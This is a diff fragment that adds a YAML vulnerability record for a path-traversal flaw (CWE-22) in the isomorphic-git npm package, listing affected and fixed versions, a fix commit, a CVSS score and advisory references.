+      - pkg:npm/isomorphic-git@1.30.2
+      - pkg:npm/isomorphic-git@1.30.3
+      - pkg:npm/isomorphic-git@1.31.0
+      - pkg:npm/isomorphic-git@1.31.1
+      - pkg:npm/isomorphic-git@1.32.0
+      - pkg:npm/isomorphic-git@1.32.1
+      - pkg:npm/isomorphic-git@1.32.2
+      - pkg:npm/isomorphic-git@1.32.3
+      - pkg:npm/isomorphic-git@1.33.0
+      - pkg:npm/isomorphic-git@1.33.1
+      - pkg:npm/isomorphic-git@1.33.2
+      - pkg:npm/isomorphic-git@1.33.3
+      - pkg:npm/isomorphic-git@1.34.0
+      - pkg:npm/isomorphic-git@1.34.1
+      - pkg:npm/isomorphic-git@1.34.2
+      - pkg:npm/isomorphic-git@1.35.0
+      - pkg:npm/isomorphic-git@1.35.1
+      - pkg:npm/isomorphic-git@1.36.0
+      - pkg:npm/isomorphic-git@1.36.1
+      - pkg:npm/isomorphic-git@1.36.2
+      - pkg:npm/isomorphic-git@1.36.3
+      - pkg:npm/isomorphic-git@1.37.0
+      - pkg:npm/isomorphic-git@1.37.1
+      - pkg:npm/isomorphic-git@1.37.2
+      - pkg:npm/isomorphic-git@1.37.3
+      - pkg:npm/isomorphic-git@1.37.4
+      - pkg:npm/isomorphic-git@1.37.5
+      - pkg:npm/isomorphic-git@1.37.6
+      - pkg:npm/isomorphic-git@1.37.7
+      - pkg:npm/isomorphic-git@1.37.8
+      - pkg:npm/isomorphic-git@1.37.9
+      - pkg:npm/isomorphic-git@1.38.0
+      - pkg:npm/isomorphic-git@1.38.1
+      - pkg:npm/isomorphic-git@1.38.2
+      - pkg:npm/isomorphic-git@1.38.3
+      - pkg:npm/isomorphic-git@1.38.4
+      - pkg:npm/isomorphic-git@1.38.5
+      - pkg:npm/isomorphic-git@1.38.6
+      - pkg:npm/isomorphic-git@1.38.7
+    fixed_packages:
+      - pkg:npm/isomorphic-git@1.38.8
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/isomorphic-git/isomorphic-git
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/isomorphic-git/isomorphic-git
+        commit: 4664c8e1147c3c7ba87c027e92093d28607ef4c0
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-pvh8-4vwp-j58p/GHSA-pvh8-4vwp-j58p.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-22
+references:
+  - url: https://github.com/isomorphic-git/isomorphic-git
+    reference_type:
+    reference_id:
+  - url: https://github.com/isomorphic-git/isomorphic-git/commit/4664c8e1147c3c7ba87c027e92093d28607ef4c0
+    reference_type:
+    reference_id:
+  - url: https://github.com/isomorphic-git/isomorphic-git/pull/2377
+    reference_type:
+    reference_id:
+  - url: https://github.com/isomorphic-git/isomorphic-git/releases/tag/v1.38.8
+    reference_type:
+    reference_id:
+  - url: https://github.com/isomorphic-git/isomorphic-git/security/advisories/GHSA-pvh8-4vwp-j58p
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-86017
+    reference_type:
+    reference_id: CVE-2026-86017
+exploits: []
+status: Published
+date_published: '2026-11-30 20:00:55+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.2'
+  risk_score: '3.6'
